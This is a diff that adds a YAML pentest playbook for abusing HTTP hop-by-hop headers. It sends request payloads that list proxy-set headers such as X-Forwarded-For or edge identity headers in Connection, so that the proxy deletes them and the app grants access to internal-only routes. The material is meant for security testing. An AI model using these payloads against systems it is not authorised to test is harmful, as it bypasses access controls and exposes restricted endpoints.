@@ -1,0 +1,139 @@
+schema_version: "1.1.0"
+id: hop-by-hop-header-stripping
+title: "Hop-by-hop abuse: make the proxy delete a header the app relies on"
+summary: >
+  HTTP lets a client name extra hop-by-hop headers in Connection; a proxy must remove them
+  before forwarding. If the proxy does that AFTER adding its own headers, the client can
+  name one of them (X-Forwarded-For, X-Real-IP, X-Forwarded-Proto, an auth or tenant header
+  the edge sets) and the proxy deletes it. The application then falls back: no client IP
+  usually means "came from inside" (the proxy's own address), no edge header can mean
+  "service call", no scheme can disable a redirect or a security check.
+category: web-appsec
+tags: [hop-by-hop, reverse-proxy, header-trust, access-control, ip-allowlist]
+
+target:
+  kind: web
+  base_url_var: TARGET_URL
+
+surface:
+  description: >
+    Applies when a proxy sits in front of the app and the app decides access from a header
+    the proxy sets (client IP allowlists, "internal only" routes, edge-set identity).
+  required_signals:
+    - web.proxy.present
+    - access_control.function_level.trusts_proxy_header
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+  - name: gated_path
+    type: string
+    description: A route refused as internal-only, IP-restricted or edge-authenticated.
+  - name: proxy_header
+    type: string
+    description: A header the proxy adds that the app may rely on.
+
+workflow_start: fingerprint-proxy
+steps:
+  - id: fingerprint-proxy
+    intent: >
+      Confirm a proxy (Via, Server, X-Cache, two error formats) and collect the headers it
+      adds: echo or debug endpoints, error pages, request IDs, and the usual set
+      (X-Forwarded-For, X-Real-IP, X-Forwarded-Host, X-Forwarded-Proto, Forwarded,
+      X-Client-IP, CDN headers, edge identity headers such as X-User or X-Auth-Request-*).
+    impact: read_only
+    consumes: [TARGET_URL]
+    captures:
+      - name: proxy_header
+        from: derived
+    pivots:
+      on_completion: [map-internal-gates]
+
+  - id: map-internal-gates
+    intent: >
+      Find routes refused because of where the request comes from or what the edge says:
+      "internal only", "forbidden from your network", admin or metrics paths, health and
+      config endpoints.
+    impact: read_only
+    consumes: [TARGET_URL]
+    captures:
+      - name: gated_path
+        from: derived
+    pivots:
+      on_completion: [baseline-control]
+
+  - id: baseline-control
+    intent: >
+      Confirm the refusal, and that spoofing the header directly does NOT work (the proxy
+      overwrites a client-sent X-Forwarded-For); otherwise this is plain header spoofing.
+    impact: read_only
+    consumes: [gated_path]
+    payloads:
+      - "GET {{gated_path}}   expect: 403"
+      - "GET {{gated_path}}   X-Forwarded-For: 127.0.0.1   expect: still 403 (the proxy overwrites it)"
+    success_indicators:
+      - kind: http
+        status: 403
+        match: "refused, also with a spoofed header"
+        confidence: high
+    pivots:
+      on_success: [strip-via-connection]
+      on_failure: [done-negative]
+
+  - id: strip-via-connection
+    intent: >
+      Name each candidate proxy header in Connection, one per request, and compare with
+      the baseline. Any change in status, length or content means the header was removed
+      and the app noticed. Then target the gated path.
+    impact: noisy
+    consumes: [gated_path, proxy_header]
+    payloads:
+      - "GET {{gated_path}}   Connection: close, X-Forwarded-For"
+      - "GET {{gated_path}}   Connection: keep-alive, X-Real-IP   |   , Forwarded   |   , X-Forwarded-Proto   |   , {{proxy_header}}"
+      - "Several at once: Connection: close, X-Forwarded-For, X-Real-IP, Forwarded"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "the gated route answers, where the baseline was 403"
+        confidence: high
+        note: >
+          Some proxies refuse to strip headers they set (or reject such requests): a 400 or
+          an unchanged response for every header ends this playbook.
+    pivots:
+      on_success: [verify]
+      on_failure: [done-negative]
+
+  - id: verify
+    intent: >
+      Repeat the request, then send the same request without the Connection header to show
+      the difference is caused by the stripped header alone.
+    impact: read_only
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "gated content with the Connection header, 403 without it"
+        confidence: high
+    pivots:
+      on_success: [done-positive]
+      on_failure: [done-negative]
+
+  - id: done-positive
+    intent: Terminal - a client-nominated hop-by-hop header removed a header the app trusts.
+    impact: read_only
+
+  - id: done-negative
+    intent: >
+      Terminal - the proxy strips client-nominated headers before adding its own, refuses to
+      strip them, or the app does not fall back to trusting a missing header.
+    impact: read_only
+
+verified_against:
+  provenance: lab_verified
+  target_lab: labs/reference/hop-by-hop-header-stripping.lab.mjs
+  date: "2026-12-06"
+
+references:
+  - "RFC 9110 section 7.6.1 (Connection: hop-by-hop fields)"
+  - "Nathan Davison, Abusing HTTP hop-by-hop request headers (2019)"
+  - "CWE-290 (Authentication Bypass by Spoofing), CWE-436"
